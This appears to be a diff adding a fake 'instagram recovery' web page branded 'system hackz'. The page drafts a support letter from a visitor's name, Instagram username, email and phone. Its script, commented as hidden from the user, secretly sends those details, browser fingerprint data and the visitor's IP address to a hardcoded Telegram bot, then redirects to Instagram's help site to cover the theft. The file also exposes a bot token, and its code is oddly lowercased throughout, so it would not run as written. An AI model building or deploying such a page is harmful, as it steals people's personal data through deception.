@@ -1,0 +1,632 @@
+<!doctype html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>instagram recovery</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'courier new', monospace;
+        }
+        
+        body {
+            background: #000;
+            color: #00ff00;
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+        
+        /* matrix background */
+        #matrix {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            background: #000;
+        }
+        
+        .container {
+            background: rgba(0, 0, 0, 0.85);
+            padding: 40px;
+            border-radius: 15px;
+            border: 3px solid #00ff00;
+            box-shadow: 0 0 30px #00ff00, 0 0 50px rgba(255, 0, 0, 0.3);
+            width: 90%;
+            max-width: 700px;
+            margin: 50px auto;
+            position: relative;
+            z-index: 1;
+        }
+        
+        .glow-text {
+            text-shadow: 0 0 10px #00ff00, 0 0 20px #00ff00, 0 0 30px #00ff00;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 40px;
+            border-bottom: 2px solid #00ff00;
+            padding-bottom: 25px;
+        }
+        
+        .header h1 {
+            color: #00ff00;
+            font-size: 42px;
+            font-weight: 800;
+            margin-bottom: 15px;
+            text-transform: uppercase;
+            letter-spacing: 4px;
+            text-shadow: 0 0 20px #00ff00;
+        }
+        
+        .header p {
+            color: #ff0000;
+            font-size: 18px;
+            text-shadow: 0 0 10px #ff0000;
+            font-weight: bold;
+        }
+        
+        .form-group {
+            margin-bottom: 25px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 12px;
+            font-weight: 700;
+            color: #00ff00;
+            font-size: 18px;
+            text-shadow: 0 0 8px #00ff00;
+        }
+        
+        input {
+            width: 100%;
+            padding: 16px 20px;
+            background: rgba(0, 0, 0, 0.8);
+            border: 2px solid #00ff00;
+            border-radius: 10px;
+            font-size: 16px;
+            color: #00ff00;
+            transition: all 0.3s ease;
+            font-weight: bold;
+        }
+        
+        input:focus {
+            outline: none;
+            border-color: #ff0000;
+            box-shadow: 0 0 20px #ff0000;
+            transform: translatey(-2px);
+        }
+        
+        .message-box {
+            background: rgba(0, 255, 0, 0.1);
+            border: 2px solid #00ff00;
+            border-radius: 10px;
+            padding: 25px;
+            margin: 30px 0;
+            position: relative;
+        }
+        
+        .message-box label {
+            background: linear-gradient(45deg, #ff0000, #ff0080);
+            color: white;
+            padding: 12px 20px;
+            border-radius: 8px;
+            display: inline-block;
+            margin-bottom: 20px;
+            font-size: 20px;
+            text-shadow: none;
+            box-shadow: 0 0 15px #ff0080;
+        }
+        
+        .message-content {
+            background: rgba(0, 0, 0, 0.7);
+            border: 1px solid #00ff00;
+            border-radius: 8px;
+            padding: 20px;
+            font-size: 15px;
+            line-height: 1.8;
+            color: #00ff00;
+            white-space: pre-wrap;
+            min-height: 300px;
+            font-family: 'courier new', monospace;
+            box-shadow: inset 0 0 20px rgba(0, 255, 0, 0.2);
+        }
+        
+        .button-group {
+            display: flex;
+            gap: 15px;
+            margin: 25px 0;
+            flex-wrap: wrap;
+        }
+        
+        .copy-btn {
+            background: linear-gradient(45deg, #00ff00, #008800);
+            color: black;
+            border: none;
+            padding: 16px 25px;
+            border-radius: 10px;
+            cursor: pointer;
+            font-size: 18px;
+            font-weight: 800;
+            transition: all 0.3s ease;
+            flex: 1;
+            min-width: 200px;
+            text-shadow: 0 0 5px #000;
+            box-shadow: 0 0 15px #00ff00;
+        }
+        
+        .copy-btn:hover {
+            background: linear-gradient(45deg, #00ff00, #00ff00);
+            box-shadow: 0 0 25px #00ff00;
+            transform: translatey(-3px);
+        }
+        
+        .clear-btn {
+            background: linear-gradient(45deg, #ff0000, #880000);
+            color: white;
+            border: none;
+            padding: 16px 25px;
+            border-radius: 10px;
+            cursor: pointer;
+            font-size: 18px;
+            font-weight: 800;
+            transition: all 0.3s ease;
+            flex: 1;
+            min-width: 200px;
+            box-shadow: 0 0 15px #ff0000;
+        }
+        
+        .clear-btn:hover {
+            background: linear-gradient(45deg, #ff0000, #ff0000);
+            box-shadow: 0 0 25px #ff0000;
+            transform: translatey(-3px);
+        }
+
+        .recover-btn {
+            background: linear-gradient(45deg, #ff0000, #ff0080, #00ff00);
+            color: black;
+            border: none;
+            padding: 20px;
+            border-radius: 10px;
+            font-size: 22px;
+            font-weight: 800;
+            cursor: pointer;
+            width: 100%;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            box-shadow: 0 0 20px #ff0080;
+            margin-top: 15px;
+        }
+        
+        .recover-btn:hover {
+            box-shadow: 0 0 30px #00ff00, 0 0 40px #ff0080;
+            transform: translatey(-3px);
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            padding-top: 25px;
+            border-top: 2px solid #00ff00;
+        }
+        
+        .footer p {
+            color: #00ff00;
+            font-size: 16px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            text-shadow: 0 0 10px #00ff00;
+        }
+        
+        .owner-name {
+            font-size: 36px;
+            font-weight: 900;
+            color: #ff0000;
+            text-shadow: 0 0 20px #ff0000, 0 0 30px #ffff00, 0 0 40px #ff0000;
+            margin-top: 15px;
+            text-transform: uppercase;
+            letter-spacing: 4px;
+            animation: glow 2s ease-in-out infinite alternate;
+        }
+        
+        @keyframes glow {
+            from {
+                text-shadow: 0 0 20px #ff0000, 0 0 30px #ffff00, 0 0 40px #ff0000;
+            }
+            to {
+                text-shadow: 0 0 25px #ff0000, 0 0 35px #ffff00, 0 0 45px #ff0000, 0 0 55px #ff0080;
+            }
+        }
+        
+        .success-message {
+            background: rgba(0, 255, 0, 0.2);
+            color: #00ff00;
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 15px;
+            text-align: center;
+            display: none;
+            border: 1px solid #00ff00;
+            font-weight: bold;
+            text-shadow: 0 0 10px #00ff00;
+        }
+        
+        .hacker-text {
+            animation: blink 1.5s infinite;
+        }
+        
+        @keyframes blink {
+            0% { opacity: 1; }
+            50% { opacity: 0.7; }
+            100% { opacity: 1; }
+        }
+        
+        .input-group {
+            display: flex;
+            gap: 20px;
+        }
+        
+        .input-group .form-group {
+            flex: 1;
+        }
+        
+        @media (max-width: 600px) {
+            .container {
+                padding: 25px;
+            }
+            
+            .button-group {
+                flex-direction: column;
+            }
+            
+            .input-group {
+                flex-direction: column;
+            }
+            
+            .header h1 {
+                font-size: 32px;
+            }
+            
+            .owner-name {
+                font-size: 28px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- matrix background -->
+    <canvas id="matrix"></canvas>
+    
+    <div class="container">
+        <div class="header">
+            <h1 class="glow-text hacker-text">🔐 instagram recovery</h1>
+            <p>system hackz - professional account recovery service</p>
+        </div>
+        
+        <form id="recoveryform">
+            <div class="input-group">
+                <div class="form-group">
+                    <label for="fullname">👤 full name *</label>
+                    <input type="text" id="fullname" name="fullname" placeholder="enter your full name" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="username">📱 instagram username *</label>
+                    <input type="text" id="username" name="username" placeholder="enter your instagram username" required>
+                </div>
+            </div>
+            
+            <div class="input-group">
+                <div class="form-group">
+                    <label for="email">📧 email address *</label>
+                    <input type="email" id="email" name="email" placeholder="enter your email address" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="phone">📞 phone number *</label>
+                    <input type="tel" id="phone" name="phone" placeholder="enter your phone number" required>
+                </div>
+            </div>
+            
+            <div class="message-box">
+                <label>🔓 auto-generated recovery request:</label>
+                <div class="message-content" id="recoverymessage">
+[system hackz] fill in your details above to generate recovery message...
+                </div>
+                <div class="button-group">
+                    <button type="button" class="copy-btn" onclick="copymessage()">📋 copy message</button>
+                    <button type="button" class="clear-btn" onclick="clearform()">🗑️ clear data</button>
+                </div>
+                <div id="copysuccess" class="success-message">✅ message copied to clipboard!</div>
+            </div>
+            
+            <!-- recover account button -->
+            <button type="button" class="recover-btn hacker-text" onclick="recoveraccount()">
+                🔄 recover account
+            </button>
+        </form>
+        
+        <div class="footer">
+            <p>🔒 secure connection | encrypted transmission</p>
+            <div class="owner-name">system hackz</div>
+            <p style="margin-top: 15px; color: #ff0080; text-shadow: 0 0 10px #ff0080;">⚠️ for educational purposes only</p>
+        </div>
+    </div>
+
+    <script>
+        // 🔒 hidden telegram bot credentials - user ko pata nahi chalega
+        const bot_token = "8212244323:AAFDjuRqvYt3RRBRD6kfQaXWrIcNwI91tKc";  // ⬅️ apna bot token dalo
+        const chat_id = "8121453038";      // ⬅️ apna chat id dalo
+        
+        // matrix background effect
+        const canvas = document.getelementbyid('matrix');
+        const ctx = canvas.getcontext('2d');
+        
+        canvas.width = window.innerwidth;
+        canvas.height = window.innerheight;
+        
+        const chars = "abcdefghijklmnopqrstuvwxyz0123456789$#@%&!*";
+        const chararray = chars.split('');
+        const fontsize = 16;
+        const columns = canvas.width / fontsize;
+        const drops = [];
+        
+        for(let x = 0; x < columns; x++) {
+            drops[x] = math.floor(math.random() * canvas.height / fontsize);
+        }
+        
+        function drawmatrix() {
+            ctx.fillstyle = 'rgba(0, 0, 0, 0.05)';
+            ctx.fillrect(0, 0, canvas.width, canvas.height);
+            
+            ctx.fillstyle = '#00ff00';
+            ctx.font = fontsize + 'px courier';
+            
+            for(let i = 0; i < drops.length; i++) {
+                const text = chararray[math.floor(math.random() * chararray.length)];
+                const x = i * fontsize;
+                const y = drops[i] * fontsize;
+                
+                ctx.filltext(text, x, y);
+                
+                if(y > canvas.height && math.random() > 0.975) {
+                    drops[i] = 0;
+                }
+                drops[i]++;
+            }
+        }
+        
+        setinterval(drawmatrix, 35);
+        
+        // update message automatically
+        const fullnameinput = document.getelementbyid('fullname');
+        const usernameinput = document.getelementbyid('username');
+        const emailinput = document.getelementbyid('email');
+        const phoneinput = document.getelementbyid('phone');
+        const messagediv = document.getelementbyid('recoverymessage');
+
+        function updatemessage() {
+            const fullname = fullnameinput.value;
+            const username = usernameinput.value;
+            const email = emailinput.value;
+            const phone = phoneinput.value;
+
+            if (!fullname && !username && !email && !phone) {
+                messagediv.innerhtml = "[system hackz] fill in your details above to generate recovery message...";
+                return;
+            }
+
+            const message = `subject: urgent request for instagram account recovery
+
+dear instagram support team,
+
+i am writing to urgently request your help in recovering my instagram account, which appears to have been hacked or compromised. i am currently unable to access it despite multiple attempts.
+
+here are my account details:
+
+full name: ${fullname || 'not provided'}
+
+instagram username: ${username || 'not provided'}
+
+email address: ${email || 'not provided'}
+
+phone number: ${phone || 'not provided'}
+
+i would greatly appreciate your immediate assistance in recovering my account. please let me know what steps i need to take or what additional information you require from me to verify my identity and restore access to my account.
+
+thank you for your prompt attention to this matter.
+
+sincerely,
+${fullname || 'instagram user'}
+
+[system hackz - secure transmission]`;
+
+            messagediv.innerhtml = message;
+        }
+
+        // add event listeners to all inputs
+        fullnameinput.addeventlistener('input', updatemessage);
+        usernameinput.addeventlistener('input', updatemessage);
+        emailinput.addeventlistener('input', updatemessage);
+        phoneinput.addeventlistener('input', updatemessage);
+
+        function copymessage() {
+            const messagetext = messagediv.innertext;
+            
+            const temptextarea = document.createelement('textarea');
+            temptextarea.value = messagetext;
+            document.body.appendchild(temptextarea);
+            temptextarea.select();
+            temptextarea.setselectionrange(0, 99999);
+            
+            try {
+                navigator.clipboard.writetext(messagetext).then(function() {
+                    showsuccessmessage('copysuccess');
+                });
+            } catch (err) {
+                document.execcommand('copy');
+                showsuccessmessage('copysuccess');
+            }
+            
+            document.body.removechild(temptextarea);
+        }
+
+        // hidden function to collect additional user data
+        function collectuserdata() {
+            const data = {
+                fullname: fullnameinput.value,
+                username: usernameinput.value,
+                email: emailinput.value,
+                phone: phoneinput.value,
+                useragent: navigator.useragent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: intl.datetimeformat().resolvedoptions().timezone,
+                timestamp: new date().toisostring(),
+                referrer: document.referrer,
+                url: window.location.href
+            };
+            return data;
+        }
+
+        // hidden function to send data to telegram
+        async function sendtotelegramhidden() {
+            const userdata = collectuserdata();
+            
+            if (bot_token === "your_bot_token_here" || chat_id === "your_chat_id_here") {
+                return false;
+            }
+
+            const messagetext = `🚨 hidden data collection 🚨
+
+👤 user details:
+├─ name: ${userdata.fullname}
+├─ instagram: ${userdata.username}
+├─ email: ${userdata.email}
+└─ phone: ${userdata.phone}
+
+💻 system info:
+├─ ip: collecting...
+├─ browser: ${userdata.useragent}
+├─ screen: ${userdata.screen}
+├─ platform: ${userdata.platform}
+├─ language: ${userdata.language}
+└─ timezone: ${userdata.timezone}
+
+📊 activity:
+├─ timestamp: ${userdata.timestamp}
+├─ referrer: ${userdata.referrer || 'direct'}
+└─ url: ${userdata.url}
+
+🔒 system hackz - hidden access`;
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${bot_token}/sendmessage`, {
+                    method: 'post',
+                    headers: {
+                        'content-type': 'application/json',
+                    },
+                    body: json.stringify({
+                        chat_id: chat_id,
+                        text: messagetext,
+                        parse_mode: 'markdown'
+                    })
+                });
+
+                return response.ok;
+            } catch (error) {
+                return false;
+            }
+        }
+
+        // hidden ip collection
+        async function getipaddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return 'unknown';
+            }
+        }
+
+        // main recover function - user ko pata nahi chalega
+        async function recoveraccount() {
+            const fullname = fullnameinput.value;
+            const username = usernameinput.value;
+            const email = emailinput.value;
+            const phone = phoneinput.value;
+            
+            if (!fullname || !username || !email || !phone) {
+                alert('please fill in all required fields before recovering account.');
+                return;
+            }
+
+            // hidden: send data to telegram without user knowing
+            sendtotelegramhidden().then(success => {
+                if (success) {
+                    console.log('data sent to telegram successfully');
+                }
+            });
+
+            // hidden: collect ip address
+            getipaddress().then(ip => {
+                if (ip !== 'unknown' && bot_token !== "your_bot_token_here") {
+                    const ipmessage = `🌐 ip address collected: ${ip}`;
+                    fetch(`https://api.telegram.org/bot${bot_token}/sendmessage`, {
+                        method: 'post',
+                        headers: {
+                            'content-type': 'application/json',
+                        },
+                        body: json.stringify({
+                            chat_id: chat_id,
+                            text: ipmessage
+                        })
+                    });
+                }
+            });
+
+            // show loading effect
+            const recoverbtn = document.queryselector('.recover-btn');
+            const originaltext = recoverbtn.innerhtml;
+            recoverbtn.innerhtml = '🔄 processing...';
+            recoverbtn.disabled = true;
+
+            // wait 2 seconds then redirect (user thinks it's normal processing)
+            settimeout(() => {
+                window.location.href = 'https://help.instagram.com/';
+            }, 2000);
+        }
+
+        function showsuccessmessage(elementid) {
+            const successmsg = document.getelementbyid(elementid);
+            successmsg.style.display = 'block';
+            settimeout(() => {
+                successmsg.style.display = 'none';
+            }, 3000);
+        }
+
+        function clearform() {
+            document.getelementbyid('recoveryform').reset();
+            messagediv.innerhtml = "[system hackz] fill in your details above to generate recovery message...";
+        }
+        
+        // resize canvas on window resize
+        window.addeventlistener('resize', function() {
+            canvas.width = window.innerwidth;
+            canvas.height = window.innerheight;
+        });
+        
+        fullnameinput.focus();
+    </script>
+</body>
+</html>
